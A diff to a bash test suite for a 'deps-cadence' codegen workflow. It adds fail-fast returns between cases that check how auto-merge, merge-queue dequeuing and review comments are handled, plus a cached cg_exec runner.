     cg_stub
@@ -2928,6 +3080,7 @@ STUBEOF
     ! cg_called 'pr merge' || cg_fail "not substantive: auto-merge was disabled anyway"
     ! cg_called 'pr comment' || cg_fail "not substantive: a review comment was posted anyway"
     [ "$(cat "$GHS/armed")" = true ] || cg_fail "not substantive: auto-merge is no longer armed"
+    cg_ff && return 1
 
     cg_push_repo push-sub false true; printf 'REVIEW BODY\n' > "$PR_R.rt/codegen-review.md"
     cg_run_push true || cg_fail "substantive: the push step failed: $(tail -n1 "$CGW/out")"
@@ -2944,12 +3097,15 @@ STUBEOF
     ! grep -qF -- 'dequeued the PR' "$GHS/comment" 2>/dev/null || cg_fail "substantive, armed but not queued: the comment claims a dequeue"
     ! grep -qiF -- 're-arm' "$GHS/comment" 2>/dev/null || cg_fail "substantive: the comment says re-arm for a PR this workflow never armed"
     grep -qF -- 'dequeued=false, auto-merge disabled=true' "$CGW/out" || cg_fail "substantive, armed: the log does not say what was done"
+    cg_ff && return 1
 
     cg_push_repo push-unset false true; cg_run_push UNSET || cg_fail "no classification output: the push step failed"
     cg_called 'pr merge --disable-auto' || cg_fail "a missing classification was not treated as substantive"
     grep -qF 'needs a human review' "$GHS/comment" 2>/dev/null || cg_fail "no fallback review comment for a missing classification"
+    cg_ff && return 1
     cg_push_repo push-garbage false true; cg_run_push maybe || cg_fail "a garbage classification: the push step failed"
     cg_called 'pr merge --disable-auto' || cg_fail "a classification other than an explicit false was not treated as substantive"
+    cg_ff && return 1
 
     cg_push_repo push-queued true false; cg_run_push true || cg_fail "queued: the push step failed: $(tail -n1 "$CGW/out")"
     cg_called dequeuePullRequest || cg_fail "substantive while queued: the PR was not dequeued"
@@ -2957,10 +3113,12 @@ STUBEOF
     ! grep -qF -- 'disabled' "$GHS/comment" 2>/dev/null || cg_fail "substantive while queued (not armed): the comment claims a disable that never happened"
     grep -qF -- 'dequeued=true, auto-merge disabled=false' "$CGW/out" || cg_fail "substantive while queued: the log does not say what was done"
     [ "$(cg_remote_head)" = "$(git -C "$PR_R" rev-parse HEAD)" ] || cg_fail "substantive while queued: not pushed after dequeuing"
+    cg_ff && return 1
 
     cg_push_repo push-both true true; cg_run_push true || cg_fail "queued and armed: the push step failed: $(tail -n1 "$CGW/out")"
     grep -qF -- 'dequeued the PR and disabled its auto-merge' "$GHS/comment" 2>/dev/null || cg_fail "queued and armed: the comment does not say both were done"
     grep -qF -- 'dequeued=true, auto-merge disabled=true' "$CGW/out" || cg_fail "queued and armed: the log does not say both were done"
+    cg_ff && return 1
     cg_push_repo push-neither false false; cg_run_push true || cg_fail "neither queued nor armed: the push step failed: $(tail -n1 "$CGW/out")"
     grep -qF -- 'neither queued nor armed' "$GHS/comment" 2>/dev/null || cg_fail "neither queued nor armed: the comment does not say there was nothing to disable"
     for name in 'disabled' 'dequeued the PR'; do
@@ -2968,18 +3126,21 @@ STUBEOF
     done
     ! cg_called dequeuePullRequest && ! cg_called 'pr merge' || cg_fail "neither queued nor armed: the push step ran a disarm anyway"
     grep -qF -- 'dequeued=false, auto-merge disabled=false' "$CGW/out" || cg_fail "neither queued nor armed: the log does not say nothing was done"
+    cg_ff && return 1
 
     cg_push_repo push-failclear false true; touch "$GHS/fail_but_clears"
     cg_run_push true || cg_fail "a disable that failed but left the PR unarmed: the push step failed: $(tail -n1 "$CGW/out")"
     if grep -qF -- 'disabled' "$GHS/comment" 2>/dev/null; then cg_fail "a disable that failed: the comment claims it happened"; fi
     grep -qF -- 'neither queued nor armed' "$GHS/comment" 2>/dev/null || cg_fail "a disable that failed: the comment does not fall back to 'nothing done'"
     grep -qF -- 'auto-merge disabled=false' "$CGW/out" || cg_fail "a disable that failed: the log claims a disable"
+    cg_ff && return 1
 
     cg_push_repo push-failclearq true false; touch "$GHS/fail_dequeue_clears"
     cg_run_push true || cg_fail "a dequeue that failed but left the PR out of the queue: the push step failed: $(tail -n1 "$CGW/out")"
     if grep -qF -- 'dequeued' "$GHS/comment" 2>/dev/null; then cg_fail "a dequeue that failed: the comment claims it happened"; fi
     grep -qF -- 'neither queued nor armed' "$GHS/comment" 2>/dev/null || cg_fail "a dequeue that failed: the comment does not fall back to 'nothing done'"
     grep -qF -- 'dequeued=false' "$CGW/out" || cg_fail "a dequeue that failed: the log claims a dequeue"
+    cg_ff && return 1
 
     cg_push_repo push-faildisarm false true; touch "$GHS/fail_disable"
     if cg_run_push true; then cg_fail "a failed disarm did not fail the push step"; fi
@@ -2987,6 +3148,21 @@ STUBEOF
     [ "$(cg_remote_head)" = "$OLD_HEAD" ] || cg_fail "a failed disarm still pushed"
     ! cg_called 'pr comment' || cg_fail "a failed disarm still posted a comment"
     return "$cg_rc"
+}
+
+cg_exec() { # <codegen template> — 0 when every executed rule holds
+    cg_rc=0
+    cg_ctx "$1" || return 1
+    local k rc=0
+    k="$({ cat "$VAL"; printf '%s\n' "$SUBJ"; } | cksum | awk '{print $1 "-" $2}')"
+    ccache_run cg-val "$k" cg_exec_validate || { rc=1; [ "$in_mut" -eq 1 ] && return 1; }
+    k="$(cksum < "$GLB" | awk '{print $1 "-" $2}')"
+    ccache_run cg-glob "$k" cg_exec_glob || { rc=1; [ "$in_mut" -eq 1 ] && return 1; }
+    k="$({ cat "$CLS"; printf '%s\n' "$SUBJ"; } | cksum | awk '{print $1 "-" $2}')"
+    ccache_run cg-cls "$k" cg_exec_classify || { rc=1; [ "$in_mut" -eq 1 ] && return 1; }
+    k="$({ cat "$PSH"; printf '%s\n' "$SUBJ"; } | cksum | awk '{print $1 "-" $2}')"
+    ccache_run cg-push "$k" cg_exec_push || rc=1
+    return "$rc"
 }
 
 echo "deps-cadence codegen:"
